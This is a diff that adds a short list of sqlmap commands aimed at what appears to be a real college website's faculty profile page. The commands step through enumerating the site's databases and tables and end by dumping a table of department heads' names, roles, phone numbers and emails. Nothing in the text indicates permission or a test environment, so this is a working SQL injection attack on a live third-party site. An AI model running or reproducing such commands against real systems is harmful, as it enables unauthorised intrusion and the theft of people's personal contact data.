@@ -1,0 +1,10 @@
+  sudo sqlmap -u https://jspmicoer.edu.in/faculty_profile.php?id=65 --dbs
+ 
+  sudo sqlmap -u https://jspmicoer.edu.in/faculty_profile.php?id=65 -D u206194013_ICOER02MAR20 --tables
+  sudo sqlmap -u https://jspmicoer.edu.in/faculty_profile.php?id=65 --dbs
+  sudo sqlmap -u https://jspmicoer.edu.in/faculty_profile.php?id=65 -D information_schema --tables
+  sudo sqlmap -u https://jspmicoer.edu.in/faculty_profile.php?id=65 -D information_schema -T user_variables --columns
+  sudo sqlmap -u https://jspmicoer.edu.in/faculty_profile.php?id=65 -D u206194013_ICOER02MAR20 --tables
+  sudo sqlmap -u https://jspmicoer.edu.in/faculty_profile.php?id=65 -D u206194013_ICOER02MAR20 -T
+  sudo sqlmap -u https://jspmicoer.edu.in/faculty_profile.php?id=65 -D u206194013_ICOER02MAR20 -T departmental_head_emails --columns
+  sudo sqlmap -u https://jspmicoer.edu.in/faculty_profile.php?id=65 -D u206194013_ICOER02MAR20 -T departmental_head_emails -C name,role,contact_number,email,id --dump
